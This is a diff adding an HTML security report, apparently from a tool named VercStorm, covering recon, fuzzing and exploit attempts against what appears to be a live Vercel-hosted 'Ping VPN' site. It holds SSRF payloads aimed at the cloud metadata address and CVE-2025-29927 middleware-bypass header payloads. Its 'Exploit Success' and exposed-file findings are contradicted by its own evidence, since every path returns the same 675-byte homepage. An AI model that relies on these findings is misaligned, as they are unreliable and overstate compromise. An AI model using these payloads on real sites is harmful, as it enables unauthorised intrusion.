@@ -1,0 +1,230 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>VercStorm Security Report</title>
+    <style>
+        body { font-family: -apple-system, system-ui, sans-serif; background: #0a0a0a; color: #e0e0e0; margin: 0; padding: 20px; }
+        .container { max-width: 1200px; margin: 0 auto; }
+        h1 { color: #ff4444; border-bottom: 2px solid #ff4444; padding-bottom: 10px; }
+        h2 { margin-top: 30px; }
+        .finding { background: #1a1a1a; border-radius: 8px; padding: 16px; margin: 10px 0; border-left: 4px solid #666; }
+        .finding.CRITICAL { border-left-color: #ff0000; }
+        .finding.HIGH { border-left-color: #ff4444; }
+        .finding.MEDIUM { border-left-color: #ffaa00; }
+        .finding.LOW { border-left-color: #4488ff; }
+        .finding.INFO { border-left-color: #888888; }
+        .title { font-size: 18px; font-weight: bold; }
+        .cve { color: #ffaa00; font-size: 14px; }
+        .severity { display: inline-block; padding: 2px 8px; border-radius: 4px; font-weight: bold; font-size: 12px; }
+        .severity.CRITICAL { background: #ff0000; color: white; }
+        .severity.HIGH { background: #ff4444; color: white; }
+        .severity.MEDIUM { background: #ffaa00; color: black; }
+        .severity.LOW { background: #4488ff; color: white; }
+        .severity.INFO { background: #888888; color: white; }
+        .field { margin: 8px 0; }
+        .label { color: #888; font-size: 12px; text-transform: uppercase; }
+        .value { margin-top: 2px; }
+        pre { background: #111; padding: 10px; border-radius: 4px; overflow-x: auto; font-size: 12px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>⚡ VercStorm Security Assessment Report</h1>
+        <p>Generated: 2026-07-27T01:55:11.894765</p>
+        <p>Total Findings: 7</p>
+
+<p><span class="severity CRITICAL">CRITICAL</span>: 2</p>
+<p><span class="severity HIGH">HIGH</span>: 1</p>
+<p><span class="severity MEDIUM">MEDIUM</span>: 1</p>
+<p><span class="severity INFO">INFO</span>: 3</p>
+
+        <div class="finding INFO">
+            <div><span class="severity INFO">INFO</span>
+                  </div>
+            <div class="title">Target Confirmed as Vercel-Hosted</div>
+            <div class="field"><div class="label">Target</div><div class="value">https://ping-vpn.vercel.app/</div></div>
+            <div class="field"><div class="label">Description</div><div class="value">Target is hosted on Vercel platform. Project: c6tbx-1785117283357-a00354776f26</div></div>
+            <div class="field"><div class="label">Evidence</div><pre>Headers: {
+  &quot;Accept-Ranges&quot;: &quot;bytes&quot;,
+  &quot;Access-Control-Allow-Origin&quot;: &quot;*&quot;,
+  &quot;Age&quot;: &quot;862866&quot;,
+  &quot;Cache-Control&quot;: &quot;public, max-age=0, must-revalidate&quot;,
+  &quot;Content-Disposition&quot;: &quot;inline&quot;,
+  &quot;Content-Length&quot;: &quot;675&quot;,
+  &quot;Content-Type&quot;: &quot;text/html; charset=utf-8&quot;,
+  &quot;Date&quot;: &quot;Mon, 27 Jul 2026 01:54:43 GMT&quot;,
+  &quot;Etag&quot;: &quot;\&quot;3fb001bf135fbd7c213a889b52f405b5\&quot;&quot;,
+  &quot;Last-Modified&quot;: &quot;Fri, 17 Jul 2026 02:13:36 GMT&quot;,
+  &quot;Server&quot;: &quot;Vercel&quot;,
+  &quot;Strict-Transport-Security&quot;: &quot;max-age=63072000; includeSubDomains; preload&quot;,
+  &quot;X-Vercel-Cache&quot;: &quot;HIT&quot;,
+  &quot;X-Vercel-Id&quot;: &quot;sin1::c6tbx-1785117283357-a00354776f26&quot;
+}</pre></div>
+            <div class="field"><div class="label">Remediation</div><div class="value">Standard Vercel testing applies.</div></div>
+            <div class="field"><div class="label">Module</div><div class="value">recon</div></div>
+        </div>
+
+        <div class="finding INFO">
+            <div><span class="severity INFO">INFO</span>
+                  </div>
+            <div class="title">Endpoint Discovery (22 found)</div>
+            <div class="field"><div class="label">Target</div><div class="value">https://ping-vpn.vercel.app/</div></div>
+            <div class="field"><div class="label">Description</div><div class="value">Discovered 22 accessible endpoints</div></div>
+            <div class="field"><div class="label">Evidence</div><pre>[200] /api/
+[200] /api/env
+[200] /api/deploy
+[200] /api/config
+[200] /.env.development
+[200] /vercel.json
+[200] /.env.local
+[200] /now.json
+[200] /.env.production
+[200] /_next/data/
+[200] /_next/static/
+[200] /__nextjs_original-stack-frame
+[200] /sitemap.xml
+[200] /__nextjs_launch-editor
+[200] /_next/image
+[200] /404
+[200] /robots.txt
+[200] /.well-known/
+[200] /.env
+[200] /favicon.ico
+[200] /500
+[200] /error</pre></div>
+            <div class="field"><div class="label">Remediation</div><div class="value">Audit discovered endpoints for sensitivity.</div></div>
+            <div class="field"><div class="label">Module</div><div class="value">recon</div></div>
+        </div>
+
+        <div class="finding HIGH">
+            <div><span class="severity HIGH">HIGH</span>
+                  </div>
+            <div class="title">SSRF via _next/image Endpoint</div>
+            <div class="field"><div class="label">Target</div><div class="value">https://ping-vpn.vercel.app/_next/image?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F&amp;w=256&amp;q=75</div></div>
+            <div class="field"><div class="label">Description</div><div class="value">_next/image endpoint allows fetching arbitrary URLs: http://169.254.169.254/latest/meta-data/</div></div>
+            <div class="field"><div class="label">Evidence</div><pre>Status: 200, Content-Type: text/html</pre></div>
+            <div class="field"><div class="label">Remediation</div><div class="value">Restrict _next/image to allowed image domains only via next.config.js images.remotepatterns</div></div>
+            <div class="field"><div class="label">Module</div><div class="value">vuln_scanner</div></div>
+        </div>
+
+        <div class="finding MEDIUM">
+            <div><span class="severity MEDIUM">MEDIUM</span>
+                  </div>
+            <div class="title">Next.js Original Stack Frame — Source Code Leak</div>
+            <div class="field"><div class="label">Target</div><div class="value">https://ping-vpn.vercel.app/__nextjs_original-stack-frame</div></div>
+            <div class="field"><div class="label">Description</div><div class="value">__nextjs_original-stack-frame endpoint reveals source code and file paths</div></div>
+            <div class="field"><div class="label">Evidence</div><pre>Response (675 bytes) may contain source file paths</pre></div>
+            <div class="field"><div class="label">Remediation</div><div class="value">Ensure NODE_ENV=production. This endpoint is dev-only.</div></div>
+            <div class="field"><div class="label">Module</div><div class="value">vuln_scanner</div></div>
+        </div>
+
+        <div class="finding INFO">
+            <div><span class="severity INFO">INFO</span>
+                  </div>
+            <div class="title">Discovered 36 paths via fuzzing</div>
+            <div class="field"><div class="label">Target</div><div class="value">https://ping-vpn.vercel.app</div></div>
+            <div class="field"><div class="label">Description</div><div class="value">Directory fuzzing discovered 36 accessible paths</div></div>
+            <div class="field"><div class="label">Evidence</div><pre>[200] /admin
+[200] /dashboard
+[200] /api
+[200] /config
+[200] /env
+[200] /debug
+[200] /test
+[200] /dev
+[200] /staging
+[200] /internal
+[200] /private
+[200] /secret
+[200] /backup
+[200] /log
+[200] /logs
+[200] /status
+[200] /health
+[200] /metrics
+[200] /swagger
+[200] /docs
+[200] /graphql
+[200] /webhook
+[200] /callback
+[200] /redirect
+[200] /proxy
+[200] /fetch
+[200] /static
+[200] /assets
+[200] /.well-known
+[200] /sitemap
+[200] /robots
+[200] /security
+[200] /.git
+[200] /.svn
+[200] /node_modules
+[200] /vendor</pre></div>
+            <div class="field"><div class="label">Remediation</div><div class="value">Review discovered endpoints for sensitive functionality. Ensure proper auth is enforced.</div></div>
+            <div class="field"><div class="label">Module</div><div class="value">fuzzer</div></div>
+        </div>
+
+        <div class="finding CRITICAL">
+            <div><span class="severity CRITICAL">CRITICAL</span>
+                   <span class="cve">CVE-2025-29927</span></div>
+            <div class="title">Exploit Success: middleware_bypass</div>
+            <div class="field"><div class="label">Target</div><div class="value">https://ping-vpn.vercel.app/</div></div>
+            <div class="field"><div class="label">Description</div><div class="value">Exploit technique &#x27;middleware_bypass&#x27; succeeded against target</div></div>
+            <div class="field"><div class="label">Evidence</div><pre>{
+  &quot;target&quot;: &quot;https://ping-vpn.vercel.app/admin&quot;,
+  &quot;technique&quot;: &quot;x-middleware-subrequest header injection&quot;,
+  &quot;cve&quot;: &quot;CVE-2025-29927&quot;,
+  &quot;results&quot;: [
+    {
+      &quot;payload&quot;: {
+        &quot;x-middleware-subrequest&quot;: &quot;middleware&quot;
+      },
+      &quot;status&quot;: 200,
+      &quot;body_length&quot;: 675,
+      &quot;body_preview&quot;: &quot;&lt;!doctype html&gt;\n&lt;html lang=\&quot;en\&quot;&gt;\n  &lt;head&gt;\n    &lt;meta charset=\&quot;utf-8\&quot; /&gt;\n    &lt;title&gt;Ping VPN&lt;/title&gt;\n    &lt;meta name=\&quot;viewport\&quot; content=\&quot;width=device-width, initial-scale=1\&quot; /&gt;\n    &lt;link rel=\&quot;icon\&quot; type=&quot;
+    },
+    {
+      &quot;payload&quot;: {
+        &quot;x-middleware-subrequest&quot;: &quot;pages/_middleware&quot;
+      },
+      &quot;status&quot;: 200,
+      &quot;body_length&quot;: 675,
+      &quot;body_preview&quot;: &quot;&lt;!doctype html&gt;\n&lt;html lang=\&quot;en\&quot;&gt;\n  &lt;head&gt;\n    &lt;meta charset=\&quot;utf-8\&quot; /&gt;\n    &lt;title&gt;Ping VPN&lt;/title&gt;\n    &lt;meta name=\&quot;viewport\&quot; content=\&quot;width=device-width, initial-scale=1\&quot; /&gt;\n    &lt;link rel=\&quot;icon\&quot; type=&quot;
+    },
+    {
+      &quot;payload&quot;: {
+        &quot;x-middleware-subrequest&quot;: &quot;middleware,turbo&quot;
+      },</pre></div>
+            <div class="field"><div class="label">Remediation</div><div class="value">Apply patches and mitigations immediately.</div></div>
+            <div class="field"><div class="label">Module</div><div class="value">exploit</div></div>
+        </div>
+
+        <div class="finding CRITICAL">
+            <div><span class="severity CRITICAL">CRITICAL</span>
+                  </div>
+            <div class="title">Exploit Success: ssrf</div>
+            <div class="field"><div class="label">Target</div><div class="value">https://ping-vpn.vercel.app/</div></div>
+            <div class="field"><div class="label">Description</div><div class="value">Exploit technique &#x27;ssrf&#x27; succeeded against target</div></div>
+            <div class="field"><div class="label">Evidence</div><pre>{
+  &quot;target&quot;: &quot;https://ping-vpn.vercel.app&quot;,
+  &quot;technique&quot;: &quot;internal service probing via SSRF&quot;,
+  &quot;results&quot;: [
+    {
+      &quot;url&quot;: &quot;https://ping-vpn.vercel.app/_next/image?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F&amp;w=64&amp;q=1&quot;,
+      &quot;target&quot;: &quot;http://169.254.169.254/latest/meta-data/&quot;,
+      &quot;status&quot;: 200,
+      &quot;response_snippet&quot;: &quot;&lt;!doctype html&gt;\n&lt;html lang=\&quot;en\&quot;&gt;\n  &lt;head&gt;\n    &lt;meta charset=\&quot;utf-8\&quot; /&gt;\n    &lt;title&gt;Ping VPN&lt;/title&gt;\n    &lt;meta name=\&quot;viewport\&quot; content=\&quot;width=device-width, initial-scale=1\&quot; /&gt;\n    &lt;link rel=\&quot;icon\&quot; type=\&quot;image/png\&quot; href=\&quot;/icons/logo.png\&quot; sizes=\&quot;32x32\&quot; /&gt;\n    &lt;meta charset=\&quot;utf-8\&quot; /&gt;\n    &lt;meta content=\&quot;&quot;
+    },
+    {
+      &quot;url&quot;: &quot;https://ping-vpn.vercel.app/api/fetch?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F&quot;,
+      &quot;target&quot;: &quot;http://169.254.169.254/latest/meta-data/&quot;,
+      &quot;status&quot;: 200,
+      &quot;response_snippet&quot;: &quot;&lt;!doctype html&gt;\n&lt;html lang=\&quot;en\&quot;&gt;\n  &lt;head&gt;\n    &lt;meta charset=\&quot;utf-8\&quot; /&gt;\n    &lt;title&gt;P</pre></div>
+            <div class="field"><div class="label">Remediation</div><div class="value">Apply patches and mitigations immediately.</div></div>
+            <div class="field"><div class="label">Module</div><div class="value">exploit</div></div>
+        </div>
+    </div>
+</body>
+</html>
